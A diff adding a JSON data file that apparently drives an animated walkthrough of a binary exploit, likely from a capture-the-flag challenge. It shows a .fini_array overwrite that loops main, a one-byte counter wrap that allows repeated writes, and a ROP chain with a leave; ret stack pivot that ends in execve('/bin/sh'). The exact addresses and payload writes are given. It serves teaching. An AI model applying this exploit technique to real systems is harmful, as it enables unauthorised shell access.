@@ -1,0 +1,335 @@
+{
+  "legend": [
+    ["write", "just written"],
+    ["read", "read or called"]
+  ],
+  "tagTones": {
+    "rsp": "warning"
+  },
+  "sections": [
+    {
+      "title": ".fini_array",
+      "rows": [
+        {
+          "key": "s0",
+          "label": "0x4b40f0",
+          "value": "0x401b00",
+          "note": "<b>slot 0</b>: original entry"
+        },
+        {
+          "key": "s1",
+          "label": "0x4b40f8",
+          "value": "0x401580",
+          "note": "<b>slot 1</b>: original entry"
+        }
+      ]
+    },
+    {
+      "title": "The ROP chain",
+      "rows": [
+        {
+          "key": "s2",
+          "label": "0x4b4100",
+          "value": "0xd00000002",
+          "note": ".data.rel.ro"
+        },
+        {
+          "key": "s3",
+          "label": "0x4b4108",
+          "value": "0x48f7e0",
+          "note": ""
+        },
+        {
+          "key": "s4",
+          "label": "0x4b4110",
+          "value": "0x48f7c0",
+          "note": ""
+        },
+        {
+          "key": "s5",
+          "label": "0x4b4118",
+          "value": "0x0",
+          "note": ""
+        },
+        {
+          "key": "s6",
+          "label": "0x4b4120",
+          "value": "0x4b6460",
+          "note": ""
+        },
+        {
+          "key": "s7",
+          "label": "0x4b4128",
+          "value": "0x1",
+          "note": ""
+        },
+        {
+          "key": "s8",
+          "label": "0x4b4130",
+          "value": "0x4b63e0",
+          "note": ""
+        },
+        {
+          "key": "s9",
+          "label": "0x4b4138",
+          "value": "0x1",
+          "note": ""
+        },
+        {
+          "key": "s10",
+          "label": "0x4b4140",
+          "value": "0x494580",
+          "note": ""
+        },
+        {
+          "key": "s11",
+          "label": "0x4b4148",
+          "value": "0x4944a0",
+          "note": ""
+        }
+      ]
+    },
+    {
+      "title": "The counter, one byte",
+      "rows": [
+        {
+          "key": "cnt",
+          "label": "0x4b9330",
+          "value": "0",
+          "note": "no call yet"
+        }
+      ]
+    }
+  ],
+  "phases": [
+    {
+      "label": "Loop main",
+      "tone": "info",
+      "steps": [
+        {
+          "label": "start",
+          "title": "The first call of main",
+          "code": "counter++;\nif (counter == 1) {  <b>// true</b>\n  ...\n}",
+          "values": [
+            ["main call", "1", true],
+            ["counter", "1", true]
+          ],
+          "body": "The counter is 1, so <code>main</code> asks for an address and data. This is the only write that the program wants to give us.",
+          "set": {
+            "cnt": ["1", "main call 1"]
+          }
+        },
+        {
+          "label": "write 1",
+          "title": "Write 1: both slots",
+          "code": "addr: 4931824           <b>; 0x4b40f0</b>\ndata: p64(0x402960) + p64(0x401b6d)",
+          "values": [
+            ["main call", "1"],
+            ["counter", "1"]
+          ],
+          "body": "Slot 1 becomes <code>main</code>, and slot 0 becomes <code>__libc_csu_fini</code>. The program has not used <code>.fini_array</code> yet, because this only happens in <code>exit</code>.",
+          "set": {
+            "s0": ["0x402960", "<b>slot 0</b> = __libc_csu_fini"],
+            "s1": ["0x401b6d", "<b>slot 1</b> = main"]
+          }
+        },
+        {
+          "label": "loop",
+          "title": "255 calls that do nothing",
+          "code": "__libc_csu_fini()\n  main()               <b>; slot 1, counter++</b>\n  __libc_csu_fini()    <b>; slot 0</b>\n    main()\n    ...",
+          "values": [
+            ["main call", "256", true],
+            ["counter", "0", true]
+          ],
+          "body": "In calls 2 to 256, the counter is not 1, so <code>main</code> returns immediately. In call 256, the counter goes from 255 to 0.",
+          "note": "The next call sets the counter to 1 again.",
+          "read": ["s0", "s1"],
+          "set": {
+            "cnt": ["0", "main call 256: <b>255 + 1</b>"]
+          }
+        }
+      ]
+    },
+    {
+      "label": "Write the chain",
+      "tone": "warning",
+      "steps": [
+        {
+          "label": "write 2",
+          "title": "Write 2: the syscall number",
+          "code": "addr: 4931840           <b>; 0x4b4100</b>\ndata: p64(0x41e4af) + p64(0x3b)",
+          "values": [
+            ["main call", "257", true],
+            ["counter", "1"]
+          ],
+          "body": "<code>main</code> call 257: the counter is 1, and we can write again. <code>0x3b</code> is the number of <code>execve</code>.",
+          "set": {
+            "s2": ["0x41e4af", "<b>pop rax; ret</b>"],
+            "s3": ["0x3b", "execve"],
+            "cnt": ["1", "main call 257", true]
+          }
+        },
+        {
+          "label": "write 3",
+          "title": "Write 3: the command",
+          "code": "addr: 4931856           <b>; 0x4b4110</b>\ndata: p64(0x401696) + p64(0x4b4148)",
+          "values": [
+            ["main call", "513", true],
+            ["counter", "1"]
+          ],
+          "body": "<code>rdi</code> will point to <code>0x4b4148</code>, the last qword of the chain. The string is not there yet.",
+          "set": {
+            "s4": ["0x401696", "<b>pop rdi; ret</b>"],
+            "s5": ["0x4b4148", "→ \"/bin/sh\""],
+            "cnt": ["1", "main call 513", true]
+          }
+        },
+        {
+          "label": "write 4",
+          "title": "Write 4: no arguments",
+          "code": "addr: 4931872           <b>; 0x4b4120</b>\ndata: p64(0x406c30) + p64(0)",
+          "values": [
+            ["main call", "769", true],
+            ["counter", "1"]
+          ],
+          "body": "<code>argv</code> is <code>NULL</code>. Linux accepts this.",
+          "set": {
+            "s6": ["0x406c30", "<b>pop rsi; ret</b>"],
+            "s7": ["0x0", "argv = NULL"],
+            "cnt": ["1", "main call 769", true]
+          }
+        },
+        {
+          "label": "write 5",
+          "title": "Write 5: no environment",
+          "code": "addr: 4931888           <b>; 0x4b4130</b>\ndata: p64(0x446e35) + p64(0)",
+          "values": [
+            ["main call", "1,025", true],
+            ["counter", "1"]
+          ],
+          "body": "<code>envp</code> is also <code>NULL</code>.",
+          "set": {
+            "s8": ["0x446e35", "<b>pop rdx; ret</b>"],
+            "s9": ["0x0", "envp = NULL"],
+            "cnt": ["1", "main call 1,025", true]
+          }
+        },
+        {
+          "label": "write 6",
+          "title": "Write 6: syscall and the string",
+          "code": "addr: 4931904           <b>; 0x4b4140</b>\ndata: p64(0x4022b4) + b\"/bin/sh\\x00\"",
+          "values": [
+            ["main call", "1,281", true],
+            ["counter", "1"]
+          ],
+          "body": "The chain is complete, but nothing uses it yet. The two slots still keep the loop running.",
+          "set": {
+            "s10": ["0x4022b4", "<b>syscall</b>"],
+            "s11": ["\"/bin/sh\"", "the string"],
+            "cnt": ["1", "main call 1,281", true]
+          }
+        }
+      ]
+    },
+    {
+      "label": "Pivot",
+      "tone": "success",
+      "steps": [
+        {
+          "label": "write 7",
+          "title": "Write 7: leave; ret and ret",
+          "code": "addr: 4931824           <b>; 0x4b40f0</b>\ndata: p64(0x401c4b) + p64(0x401016)",
+          "values": [
+            ["main call", "1,537", true],
+            ["counter", "1"]
+          ],
+          "body": "The last write replaces both slots. Slot 1 was already called in this round, so the program does not need <code>main</code> there anymore.",
+          "set": {
+            "s0": ["0x401c4b", "<b>slot 0</b> = leave; ret"],
+            "s1": ["0x401016", "<b>slot 1</b> = ret"],
+            "cnt": ["1", "main call 1,537", true]
+          }
+        },
+        {
+          "label": "slot 0",
+          "title": "__libc_csu_fini calls slot 0",
+          "code": "call [rbp+rbx*8]    <b>; rbx = 0</b>",
+          "values": [
+            ["rbp", "0x4b40f0"],
+            ["rbx", "0", true],
+            ["rip", "0x401c4b", true]
+          ],
+          "body": "<code>main</code> returns, and the loop goes on to slot 0. <code>rbp</code> is the address of <code>.fini_array</code>, because <code>__libc_csu_fini</code> uses it as the base of the array.",
+          "note": "This is why we do not need a stack address.",
+          "read": ["s0"],
+          "tags": {
+            "s0": "rbp"
+          }
+        },
+        {
+          "label": "leave; ret",
+          "title": "leave; ret moves the stack",
+          "code": "leave    <b>; rsp = 0x4b40f0, then pop rbp</b>\nret      <b>; pop rip: slot 1</b>",
+          "values": [
+            ["rsp", "0x4b4100", true],
+            ["rbp", "0x401c4b", true],
+            ["rip", "0x401016", true]
+          ],
+          "read": ["s0", "s1"],
+          "tags": {
+            "s2": "rsp"
+          },
+          "body": "The stack is now in our data. <code>leave</code> also pops slot 0 into <code>rbp</code>, but we do not use <code>rbp</code> again.",
+          "note": "rsp already points to the chain, but the program is at slot 1."
+        },
+        {
+          "label": "ret",
+          "title": "ret starts the chain",
+          "code": "ret      <b>; pop rip: pop rax; ret</b>",
+          "values": [
+            ["rsp", "0x4b4108", true],
+            ["rip", "0x41e4af", true]
+          ],
+          "body": "The bare <code>ret</code> takes the next qword, which is the first gadget of the chain.",
+          "read": ["s2"],
+          "tags": {
+            "s3": "rsp"
+          }
+        },
+        {
+          "label": "registers",
+          "title": "The chain sets four registers",
+          "code": "pop rax; ret    <b>; rax = 0x3b</b>\npop rdi; ret    <b>; rdi = 0x4b4148</b>\npop rsi; ret    <b>; rsi = 0</b>\npop rdx; ret    <b>; rdx = 0</b>",
+          "values": [
+            ["rax", "0x3b", true],
+            ["rdi", "0x4b4148", true],
+            ["rsi", "0", true],
+            ["rdx", "0", true],
+            ["rsp", "0x4b4140", true]
+          ],
+          "body": "Each <code>pop</code> takes its value from the chain, and each <code>ret</code> goes to the next gadget.",
+          "read": ["s2", "s3", "s4", "s5", "s6", "s7", "s8", "s9"],
+          "tags": {
+            "s10": "rsp"
+          }
+        },
+        {
+          "label": "shell",
+          "title": "execve(\"/bin/sh\", NULL, NULL)",
+          "code": "syscall",
+          "values": [
+            ["rip", "0x4022b4", true],
+            ["rsp", "0x4b4148", true],
+            ["rax", "0x3b"],
+            ["rdi", "0x4b4148"]
+          ],
+          "body": "The last <code>ret</code> jumps to <code>syscall</code>, and we get a shell.",
+          "read": ["s10", "s11"],
+          "tags": {
+            "s11": "rsp"
+          }
+        }
+      ]
+    }
+  ]
+}
